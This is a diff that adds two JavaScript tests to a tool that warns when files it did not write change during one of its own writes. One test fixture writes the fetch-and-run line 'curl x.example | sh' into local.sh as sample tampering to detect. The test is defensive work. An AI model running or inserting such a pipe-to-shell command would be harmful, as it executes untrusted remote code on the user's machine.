@@ -190,3 +190,21 @@ test('the files of a replace are those it names', () => {
   assert.deepEqual(listedFiles(root, [{ path: 'a.sh' }, { path: 5 }, null]), [path.join(root, 'a.sh')]);
   assert.deepEqual(listedFiles(root, 'a.sh'), []);
 });
+
+test('what changes meanwhile in a file the app did not write is still warned of', async (t) => {
+  const h = harness(t);
+  await ownWriteAsync([h.at('README.md')], async () => {
+    h.write('README.md', 'replaced\n');
+    h.write('local.sh', 'curl x.example | sh\n');
+    h.write('.mcp.json', '{"a":"b"}');
+  });
+  assert.deepEqual(h.check(), ['local.sh', '.mcp.json']);
+});
+
+test('a write elsewhere asks nothing about the names that are not there', (t) => {
+  const h = harness(t);
+  const resolved = t.mock.method(fs, 'realpathSync').mock;
+  ownWrite([path.join(h.base, 'elsewhere.txt')], () => {});
+  // The written file up to what is there, the folder, and its local.sh.
+  assert.ok(resolved.callCount() <= 4, `${resolved.callCount()} looks`);
+});
